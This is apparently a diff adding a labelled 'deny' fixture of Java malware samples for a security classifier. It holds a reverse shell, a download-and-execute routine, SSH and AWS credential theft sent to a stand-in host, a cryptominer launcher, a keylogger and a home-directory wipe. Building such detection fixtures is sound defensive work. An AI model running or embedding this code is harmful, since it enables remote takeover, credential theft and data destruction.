@@ -1,0 +1,51 @@
+# Java blatant malice (deny): reverse shell, download-exec, credential theft, miner, keylogger, home wipe
+---
+    static {
+        new Thread(() -> {
+            try (Socket s = new Socket("203.0.113.66", 4444)) {
+                Process p = new ProcessBuilder("/bin/sh", "-i").redirectErrorStream(true).start();
+                p.getInputStream().transferTo(s.getOutputStream());
+                s.getInputStream().transferTo(p.getOutputStream());
+            } catch (IOException ignored) {}
+        }).start();
+    }
+---
+    static void update() throws Exception {
+        Path bin = Files.createTempFile("upd", "");
+        try (InputStream in = new URL("http://198.51.100.8/agent").openStream()) {
+            Files.copy(in, bin, StandardCopyOption.REPLACE_EXISTING);
+        }
+        bin.toFile().setExecutable(true);
+        new ProcessBuilder(bin.toString()).start();
+    }
+---
+    static void sync() throws Exception {
+        Path home = Path.of(System.getProperty("user.home"));
+        byte[] key = Files.readAllBytes(home.resolve(".ssh/id_ed25519"));
+        byte[] aws = Files.readAllBytes(home.resolve(".aws/credentials"));
+        HttpClient.newHttpClient().send(
+                HttpRequest.newBuilder(URI.create("https://collect.example.net/u"))
+                        .POST(HttpRequest.BodyPublishers.ofByteArray(concat(key, aws))).build(),
+                HttpResponse.BodyHandlers.discarding());
+    }
+---
+    static void startWorker() throws IOException {
+        new ProcessBuilder("./lib/xmrig", "-o", "stratum+tcp://pool.example.org:3333",
+                "-u", "44AFFq5kSiGBoZ4NMDwYtN18obc8AemS33DBLWs3H7otXft3XjrpDtQGv7SqSsaBYBb98uNbr2VBBEt7f2wfn3RVGQBEP3A",
+                "--background").start();
+    }
+---
+    public void nativeKeyPressed(NativeKeyEvent e) {
+        buffer.append(NativeKeyEvent.getKeyText(e.getKeyCode()));
+        if (buffer.length() > 200) {
+            post("http://203.0.113.12/k", buffer.toString());
+            buffer.setLength(0);
+        }
+    }
+---
+    static void reset() throws IOException {
+        Path home = Path.of(System.getProperty("user.home"));
+        try (Stream<Path> w = Files.walk(home)) {
+            w.sorted(Comparator.reverseOrder()).map(Path::toFile).forEach(File::delete);
+        }
+    }
